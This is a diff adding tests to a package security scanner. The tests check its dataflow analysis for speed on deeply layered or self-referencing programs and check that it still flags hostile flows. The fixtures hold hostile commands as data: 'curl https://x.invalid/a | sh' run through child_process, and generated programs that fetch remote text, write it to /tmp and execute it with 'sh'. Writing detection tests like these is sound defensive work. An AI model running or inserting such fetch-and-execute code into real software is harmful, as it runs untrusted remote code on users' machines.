@@ -15,6 +15,7 @@ import { AuditResult } from "../src/types.js";
 import { js, level, scan, scored, seal, tarball, zip } from "./helpers.js";
 import { clean } from "./shapes/clean.js";
 import { javascript } from "./shapes/javascript.js";
+import { kept } from "./shapes/kept.js";
 
 const RUN = "curl https://x.invalid/a | sh";
 const RUNS = `require("child_process").exec("${RUN}")`;
@@ -332,6 +333,31 @@ test("commands put together from millions of parts are given up on, not waited f
   assert.ok(Date.now() - start < 40_000);
 });
 
+test("small files with millions of parts in a command or a path do not hold up the scan", async () => {
+  const layers = (n: number, glue: (parts: string[]) => string) => times(7, (i) => `const a${i + 2} = ${glue(Array(n).fill(`a${i + 1}`))};`);
+  const plus = (parts: string[]) => parts.join("+");
+  const template = (parts: string[]) => `\`${parts.map((p) => `\${${p}}`).join("")}\``;
+  const joined = (parts: string[]) => `require("path").join(${parts.join(",")})`;
+  const files: Record<string, string> = {};
+  for (const [name, n, glue] of [["plus", 100, plus], ["more", 150, plus], ["template", 100, template], ["join", 100, joined]] as const) {
+    const start = `${HEAD}const a1 = process.argv[2];${layers(n, glue)}`;
+    files[`${name}-command.js`] = `${start}cp.execSync(a8);`;
+    files[`${name}-path.js`] = `${start}require("fs").writeFileSync(a8, "x");`;
+    files[`${name}-both.js`] = `${start}require("fs").renameSync(a8, a8 + ".b"); for (const p of [a8]) cp.execSync(p);`;
+  }
+  const python = times(7, (i) => `    a${i + 2} = os.path.join(${Array(100).fill(`a${i + 1}`).join(",")})\n`);
+  const start = Date.now();
+  const [js1, py1] = await Promise.all([
+    scan(files),
+    scan({ "a.py": `import os\ndef run(a1):\n${python}    open(a8, "w").write("x")\n    os.system("sh " + a8)\nrun("/tmp/a")\n` }, { ecosystem: "pypi" })
+  ]);
+  const took = Date.now() - start;
+  // They say that they were not read to the end.
+  assert.deepEqual(js1.unread.map((u) => [u.file, u.reason]).sort(), Object.keys(files).sort().map((file) => [file, "timeout"]));
+  assert.deepEqual(py1.unread.map((u) => u.reason), ["timeout"]);
+  assert.ok(took < 30_000, `took ${took} ms`);
+});
+
 test("a command in many layers or from many callers is still read to the end", async () => {
   const start = Date.now();
   const layers = (from: string) => `${HEAD}function run(c) { const a1 = c + " ", a2 = a1 + "", a3 = "" + a2, a4 = a3 + a1.slice(0, 0); cp.execSync(a4); }\nrun("${from}");`;
@@ -404,9 +430,61 @@ test("values defined in a circle", async () => {
   assert.ok(Date.now() - start < 30_000);
 });
 
+test("objects, lists and queues that are made of each other", () => {
+  const pick = random(12);
+  const one = <T>(list: T[]): T => list[pick(list.length)];
+  const name = () => one(["a", "b", "c", "q", "o", "m", "t"]);
+  const value = (depth: number): string => {
+    if (depth > 3 || pick(4) === 0) return one([name(), name(), "'x'", "'/tmp/a.sh'", "0"]);
+    const v = () => value(depth + 1);
+    return one([
+      () => `${name()}[${v()}]`, () => `${name()}.p`, () => `${name()}.shift()`, () => `${name()}.pop()`, () => `${name()}.next()`, () => `${name()}.splice(0,1)`,
+      () => `[${v()},${v()}]`, () => `[...${v()},${v()}]`, () => `({[${v()}]:${v()},p:${v()},...${name()}})`, () => `new Map([[${v()},${v()}]])`, () => `${name()}.get(${v()})`,
+      () => `Object.entries(${v()})`, () => `Object.assign(${name()},${v()})`, () => `${one(["g", "h"])}(${v()},${v()})`, () => `${name()}[Symbol.iterator]()`, () => `(${name()}=${v()})`
+    ])();
+  };
+  const step = (depth: number): string => {
+    const more = () => (depth < 2 ? step(depth + 1) : "");
+    return one([
+      () => `var ${name()}=${value(0)};`, () => `${name()}[${value(1)}]=${value(1)};`, () => `${name()}.push(${one(["", "..."])}${value(1)});`, () => `${name()}.set(${value(1)},${value(1)});`,
+      () => `for(const [p,x] of ${value(1)}){${more()}fs.writeFileSync(p,x)}`, () => `for(const k in ${name()}){${name()}[k]=${value(1)};fs.writeFileSync(k,${name()}[k])}`,
+      () => `while(${name()}=${name()}.shift()){${more()}fs.writeFileSync(${value(1)},${value(1)})}`, () => `while(q.length){const [p,x]=${name()}.pop();cp.execSync(${value(1)})}`,
+      () => `${name()}.forEach((x,p)=>{${more()}fs.writeFileSync(p,x)});`, () => `function ${one(["g", "h"])}(a,b){${more()}return ${value(1)}}`, () => `function* ${one(["g", "h"])}(a,b){yield ${value(1)}}`
+    ])();
+  };
+  const fixed = ["for(var i=0;;)var i=o[i];fs.writeFileSync(i,t)", "var a=o[b],b=o[a];fs.writeFileSync(a,b)", "var o={[o.p]:t,...o};fs.writeFileSync(o.p,o[o.p])"];
+  for (let i = 0; i < 2500; i++) {
+    const body = fixed[i] ?? Array.from({ length: 3 + pick(6) }, () => step(0)).join("\n");
+    const code = `const fs=require('fs'),cp=require('child_process');fetch('https://x.invalid').then(r=>r.text()).then(t=>{${body}})`;
+    const start = Date.now();
+    analyzeFlow(lowerJavaScript(code, "a.js"), "js", code);
+    assert.ok(Date.now() - start < 5_000, code);
+  }
+});
+
+test("objects and queues of hostile size end in time", async () => {
+  const repeat = (n: number, of: (i: number) => string) => Array.from({ length: n }, (_, i) => of(i)).join("");
+  const around = (body: string) => `const fs=require('fs'),cp=require('child_process');fetch('https://x.invalid').then(r=>r.text()).then(t=>{${body}cp.execSync('sh /tmp/f7')})`;
+  const save = "fs.writeFileSync(p,x)";
+  const found = [
+    repeat(4000, (i) => `const f${i}='/tmp/f${i}';`) + `const o={${repeat(4000, (i) => `[f${i}]:t,`)}};for(const [p,x] of Object.entries(o))${save};`,
+    `const q=[${repeat(4000, (i) => `['/tmp/f${i}',t],`)}];while(q.length){const [p,x]=q.shift();${save};cp.execSync('sh '+p)}`,
+    repeat(200, (i) => `const o${i}={['/tmp/f'+${i}]:t};`) + repeat(4000, (i) => `Object.assign(o${i % 200},o${(i * 7) % 200});`) + `for(const [p,x] of Object.entries(o7))${save};`
+  ];
+  const ended = [
+    `const o0={'/tmp/f7':t};${repeat(40, (i) => `const o${i + 1}={...o${i},...o${i}};`)}for(const [p,x] of Object.entries(o40))${save};`,
+    `const o0=[['/tmp/f7',t]];${repeat(6, (i) => `const o${i + 1}=[${`...o${i},`.repeat(50)}];`)}for(const [p,x] of o6)${save};`,
+    `const q=[['/tmp/f7',t]];while(q.length){const x=q.shift();q.push(x);q.push([x[0],x]);fs.writeFileSync(x[0],x[1])}`
+  ];
+  const start = Date.now();
+  const results = await Promise.all([...found, ...ended].map((body) => js(around(body))));
+  assert.ok(Date.now() - start < 60_000);
+  results.slice(0, found.length).forEach((r, i) => assert.equal(level(r, "SA-001"), "medium", `program ${i}`));
+});
+
 test("scrambled programs do not break the analysis", () => {
   const pick = random(11);
-  const sources = [...javascript, ...clean].filter(([, code, , ecosystem]) => typeof code === "string" && ecosystem !== "pypi").map(([, code]) => code as string);
+  const sources = [...javascript, ...kept, ...clean].filter(([, code, , ecosystem]) => typeof code === "string" && ecosystem !== "pypi").map(([, code]) => code as string);
   const words = sources.map((s) => s.match(/[A-Za-z_$][\w$]*|\d+|"[^"\n]*"|'[^'\n]*'|\s+|./gs) as string[]);
   const extra = ["(", "[", "{", "}", ")", "]", "`", "${", "=>", "...", "?.", "await ", "yield ", "/", "\\", "\0", "\ud800", "import(", "class A extends ", "new ", "function*(", "<a>", "for(const of "];
   for (let i = 0; i < 4000; i++) {
